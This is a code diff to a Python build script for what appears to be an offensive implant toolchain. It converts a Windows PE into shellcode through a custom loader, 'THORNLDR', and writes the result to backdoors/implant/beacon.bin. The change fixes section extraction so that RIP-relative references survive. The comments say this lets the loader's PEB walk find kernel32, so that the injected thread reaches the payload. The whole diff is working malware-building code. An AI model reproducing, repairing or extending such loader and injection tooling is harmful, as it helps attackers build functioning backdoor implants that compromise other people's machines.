@@ -60,7 +60,15 @@ def compile_thornldr() -> bool:
 # ── .text extraction ──────────────────────────────────────────────────────────
 def _extract_pe_text_section(exe_path: Path) -> bytes | None:
     """
-    Parse the PE/COFF file directly and return the raw bytes of the .text section.
+    Parse the PE/COFF file directly and return the stub bytes.
+
+    The stub is .text followed by any remaining sections (e.g. .data containing
+    RIP-relative constants), padded with zeros to preserve the exact VA spacing
+    between sections.  Without this, RIP-relative references from .text into
+    .data point to the wrong memory (the PE header) at runtime and the PEB walk
+    always fails — kernel32 is never found, the loader returns immediately, and
+    the injected thread dies without ever reaching the payload entry point.
+
     llvm-objcopy --output-target=binary mishandles COFF PE files with high VMAs,
     so we parse the section table ourselves.
     """
@@ -76,15 +84,43 @@ def _extract_pe_text_section(exe_path: Path) -> bytes | None:
     nsec        = _struct.unpack_from("<H", data, pe_off + 6)[0]
     opthdr_sz   = _struct.unpack_from("<H", data, pe_off + 20)[0]
     sec_tbl_off = pe_off + 24 + opthdr_sz
+
+    # Collect all sections so we can preserve VA gaps between them.
+    sections = []
     for i in range(nsec):
         off  = sec_tbl_off + i * 40
         name = data[off:off + 8].rstrip(b"\x00").decode("ascii", errors="replace")
-        vsize, _vaddr, rawsz, rawoff = _struct.unpack_from("<IIII", data, off + 8)
+        vsize, vaddr, rawsz, rawoff = _struct.unpack_from("<IIII", data, off + 8)
+        sections.append((name, vaddr, vsize, rawsz, rawoff))
+
+    # Find .text — it defines VA base 0 for the stub.
+    text = next((s for s in sections if s[0] == ".text"), None)
+    if text is None:
+        err(".text section not found in PE")
+        return None
+
+    text_name, text_vaddr, text_vsize, text_rawsz, text_rawoff = text
+    text_size = text_vsize if text_vsize else text_rawsz
+    stub = bytearray(data[text_rawoff : text_rawoff + text_size])
+
+    # Append every non-discarded section that follows .text in VA space,
+    # padding the gap between sections with zeros so RIP-relative offsets remain valid.
+    for name, vaddr, vsize, rawsz, rawoff in sections:
         if name == ".text":
-            size = vsize if vsize else rawsz   # virtual size is the actual code size
-            return data[rawoff : rawoff + size]
-    err(".text section not found in PE")
-    return None
+            continue
+        if vaddr <= text_vaddr:
+            continue  # overlapping or preceding — skip
+        size = vsize if vsize else rawsz
+        if size == 0:
+            continue
+        # VA offset from .text base to this section.
+        section_offset = vaddr - text_vaddr
+        # Extend stub with zeros to cover the gap.
+        if section_offset > len(stub):
+            stub += bytes(section_offset - len(stub))
+        stub += data[rawoff : rawoff + size]
+
+    return bytes(stub)
 
 
 def extract_stub() -> bytes | None:
@@ -133,7 +169,7 @@ def assemble_blob(stub: bytes, pe_bytes: bytes) -> bytes:
 def thornldr_implant(pe_path: Path) -> bool:
     """
     Convert a PE to a THORNLDR shellcode blob and write it to
-    backdoors/implant/beacon.bin.  Replaces donut_implant().
+    backdoors/implant/beacon.bin.
     """
     section("ThornLDR → shellcode")
 
